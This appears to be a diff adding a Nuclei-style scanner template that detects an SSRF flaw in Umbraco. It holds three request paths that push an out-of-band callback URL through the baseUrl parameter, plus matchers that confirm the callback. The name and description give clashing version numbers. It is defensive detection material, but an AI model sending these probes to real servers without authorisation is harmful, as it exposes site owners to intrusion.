@@ -1,0 +1,38 @@
+id: umbraco-base-ssrf
+name: Umbraco 8.14.1 - baseUrl Server-Side Request Forgery (SSRF)
+author: dhiyaneshDk
+severity: medium
+description: Umbraco 8.1.4.1 allows attackers to use the baseUrl parameter to several programs to perform a server-side request forgery (SSRF) attack.
+tags:
+- oast
+- edb
+- ssrf
+- umbraco
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/50462
+info:
+  cwe-id: CWE-918
+  cvss-score: 6.8
+  cvss-metrics: CVSS:3.0/AV:N/AC:H/PR:N/UI:N/S:C/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /umbraco/BackOffice/Api/Help/GetContextHelpForPage?section=content&tree=undefined&baseUrl=http://{{interactsh-url}}
+  - /umbraco/backoffice/UmbracoApi/Dashboard/GetRemoteDashboardContent?section=TryToAvoidGetCacheItem111&baseUrl=http://{{interactsh-url}}/
+  - /umbraco/backoffice/UmbracoApi/Dashboard/GetRemoteDashboardCss?section=AvoidGetCacheItem&baseUrl=http://{{interactsh-url}}/
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: interactsh_protocol
+    words:
+    - http
+  - type: dsl
+    dsl:
+    - len(body_1)==0
+    - len(body_2)==0
+    - len(body_3)==0
